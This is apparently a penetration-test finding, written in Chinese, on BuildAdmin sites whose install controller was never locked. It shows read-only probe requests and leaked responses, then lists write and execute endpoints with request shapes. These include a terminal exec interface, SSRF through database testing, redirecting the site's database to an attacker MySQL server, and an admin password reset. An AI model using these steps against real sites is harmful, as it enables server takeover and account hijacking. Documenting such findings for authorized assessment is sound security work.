@@ -1,0 +1,76 @@
+# BuildAdmin 安装控制器未上锁（public/install.lock 缺失）
+
+## 0. 识别与入口
+BuildAdmin = PHP/ThinkPHP 后台，前端 Vue。安装模块路由固定为：
+  /index.php/api/install/<method>
+源码文件 ba_Install.php（同版本 699 行），每个方法的首行守卫：
+  if ($this->isInstallComplete()) return $this->error('...系统已完成安装...');
+isInstallComplete() 仅判断 public/install.lock 是否存在。
+
+⇒ 判据只有一条：install/* 返回业务数据（code=1）而不是「系统已完成安装」。
+
+## 1. GET 环境检测（只读）
+GET /index.php/api/install/envBaseCheck HTTP/1.1
+Host: <BA_IP>
+User-Agent: <UA>
+
+HTTP/1.1 200 OK  (929 B)
+{"code":1,"data":{
+  "php_version":{"describe":"8.3.36","state":"ok"},
+  "config_is_writable":{"describe":"可写"},
+  "public_is_writable":{"describe":"可写"},
+  "php_pdo":{"describe":"已安装"},
+  "php_gd2":{"describe":"已安装"},
+  "php_proc":{"describe":"已禁用","state":"warn",
+    "link":[{"title":"proc_open和proc_close函数在php.ini中被禁用掉了"}]}}}
+
+泄露：PHP 精确版本、扩展、config/public 目录可写、proc_open/close 禁用状态。
+
+## 2. GET 绝对路径 + 写接口状态（只读）
+GET /index.php/api/install/baseConfig HTTP/1.1
+
+HTTP/1.1 200 OK  (122 B)
+{"code":1,"data":{"rootPath":"/www/wwwroot/<vhost>/","executionWebCommand":false}}
+
+rootPath = 服务器绝对路径，同时是站点 vhost 名。
+该路由的 POST 分支即「写库配置」原语（见 §4）。
+
+## 3. GET web 目录（镜像站同命中）
+GET /index.php/api/install/manualInstall HTTP/1.1
+
+HTTP/1.1 200 OK  (96 B)
+{"code":1,"data":{"webPath":"/www/wwwroot/<vhost>/web"}}
+
+webPath 是 mvDist 的移动目标（= 站点前端根目录），双站字节数一致（929 / 122 / 96）。
+
+## 4. 同守卫下的写/执行原语（源码级可达，本次未执行）
+源码行号（ba_Install.php，同版本归档）：
+  L89   terminal()            -> 终端执行接口
+  L410  testDatabase()        -> 服务端连任意 MySQL（SSRF/回连）
+  L439  baseConfig()          -> 重写 config/database.php、.env-example、buildadmin key，写 install.lock
+  L551  commandExecComplete() -> AdminModel::resetPassword() 重置后台 admin 口令
+  L627  mvDist()              -> 按 webPath 移动 dist，覆盖站点文件
+
+守卫均为 isInstallComplete()，因此 envBaseCheck 能返回业务数据 ⇒ 上述方法同样可调用。
+
+请求形状（仅说明，勿在只读窗口发）：
+  POST /index.php/api/install/baseConfig
+  Content-Type: application/x-www-form-urlencoded
+  <database 连接参数...>            # 成功后站点指向攻击者 MySQL 并自动上锁
+
+  POST /index.php/api/install/commandExecComplete
+  <新管理员口令相关字段...>          # 走 AdminModel::resetPassword
+
+  POST /index.php/api/install/testDatabase
+  host=...&port=...&user=...&pass=...&database=...
+
+## 5. 失败原因
+- code=0「系统已完成安装」：已上锁，换面。
+- 全站 404/空 body：Host 与 web root 不匹配（同 IP 多站点），用真实 vhost 名重试。
+- 200 但内容像代理页：本地 HTTP 代理介入，加 --noproxy '*'。
+- php_proc 禁用只限制 terminal 类原语，不影响 baseConfig / commandExecComplete / testDatabase。
+- baseConfig POST 成功后不可逆（改 DB 配置 + 写 install.lock），必须先在授权窗口备份 config/database.php 与 .env-example。
+
+## 6. 取证口径
+- 每次请求间隔 ≥1s，原始响应落盘（env*.json / base*.json）。
+- 记录字节数与 code/msg，作为「未上锁」的正向判据；对照一次已上锁站点的 code=0 文案即完成反向验证。
